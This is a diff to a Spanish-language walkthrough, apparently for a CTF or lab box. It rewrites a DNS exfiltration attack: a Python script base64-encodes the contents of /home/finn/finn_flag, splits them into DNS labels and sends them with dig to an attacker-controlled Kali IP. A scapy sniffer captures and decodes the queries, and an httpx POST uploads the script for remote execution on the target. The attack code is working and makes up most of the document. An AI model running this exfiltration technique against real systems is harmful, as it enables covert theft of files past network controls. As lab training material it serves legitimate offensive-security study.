@@ -283,6 +283,7 @@ del `.tmp` de cada query, sin importar si vienen en uno o dos fragmentos, y deco
 
 ```bash
 cat > /tmp/g2_dns_capture.py << 'EOF'
+import base64
 from scapy.all import sniff, DNSQR
 
 parts = {}
@@ -300,11 +301,12 @@ def handle(pkt):
 print("Escuchando UDP/53... (lanza ahora el httpx de abajo en otra terminal)")
 sniff(filter="udp port 53", prn=handle, timeout=30)
 
-hexstr = "".join(parts[t] for t in sorted(parts))
-print("\nhex concatenado:", hexstr)
+b64str = "".join(parts[t] for t in sorted(parts))
+print("\nbase64 concatenado:", b64str)
+padding = "=" * (-len(b64str) % 4)
 try:
-    print("decodificado:", bytes.fromhex(hexstr).decode(errors="replace"))
-except ValueError as e:
+    print("decodificado:", base64.b64decode(b64str + padding).decode(errors="replace"))
+except Exception as e:
     print("no se pudo decodear directo, revisar manualmente:", e)
 EOF
 sudo python3 /tmp/g2_dns_capture.py
@@ -312,29 +314,49 @@ sudo python3 /tmp/g2_dns_capture.py
 
 Si falta `scapy`: `sudo apt install -y python3-scapy`.
 
+El flag de finn es muy grande para una sola query. El script que sube a la VM es en **Python**
+(más cómodo que bash para base64 + queries) — importante configurar `dig` sin timeouts ni retries
+largos (`+time=1 +retry=0`), porque tu Kali no tiene un server DNS real respondiendo esas queries,
+así que cada una va a esperar el timeout completo igual: sin eso, el script se pasa de los 5
+segundos que te da el ejecutor y lo corta a la mitad.
+
 ```bash
 cat > ex.sh << 'EOF'
-#!/usr/bin/env bash
-KALI_IP="10.168.192.2"
-KALI_PORT=53
+#!/usr/bin/env python3
+import base64
+import subprocess
 
-ENC=$(hexdump -ve '1/1 "%02x"' /home/finn/finn_flag)
+KALI_IP = "10.168.192.2"
+CHUNK = 63  # limite de una etiqueta DNS
 
-echo "$ENC" | fold -w 126 | while read -r CHUNK; do
-  P1=${CHUNK:0:63}
-  P2=${CHUNK:63:63}
-  if [ -n "$P2" ]; then
-    QNAME="${P1}.${P2}.tmp."
-  else
-    QNAME="${P1}.tmp."
-  fi
-  dig +notcp +nosearch +retry=0 +time=1 @"$KALI_IP" -p "$KALI_PORT" "$QNAME" A >/dev/null 2>&1
-done
+with open("/home/finn/finn_flag", "rb") as f:
+    enc = base64.b64encode(f.read()).decode().rstrip("=")
+
+labels = [enc[i:i + CHUNK] for i in range(0, len(enc), CHUNK)]
+
+# agrupamos de a 2 etiquetas por query (126 caracteres de datos, dentro del limite de 253 del nombre)
+for i in range(0, len(labels), 2):
+    qname = ".".join(labels[i:i + 2]) + ".tmp"
+    subprocess.run(
+        ["dig", "+notcp", "+nosearch", "+retry=0", "+time=1", f"@{KALI_IP}", qname, "A"],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+    )
 EOF
-
-httpx -m POST -d user 'finn' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+chmod +x ex.sh
 ```
 
+**Paso 0 — probar local primero** (con el capturador de arriba ya escuchando, apuntando a vos
+mismo en vez de a la VM):
+
 ```bash
-echo "<hex_completo_concatenado>" | xxd -r -p
+echo -n "flag de prueba mas largo que una sola etiqueta DNS de 63 caracteres para forzar el split" > /tmp/prueba_flag_grande
+sed -e "s#/home/finn/finn_flag#/tmp/prueba_flag_grande#" -e 's/10\.168\.192\.2/127.0.0.1/' ex.sh > ex_local_test.py
+chmod +x ex_local_test.py
+./ex_local_test.py
+```
+
+Si el capturador decodifica el texto de prueba completo, subí el real:
+
+```bash
+httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
 ```
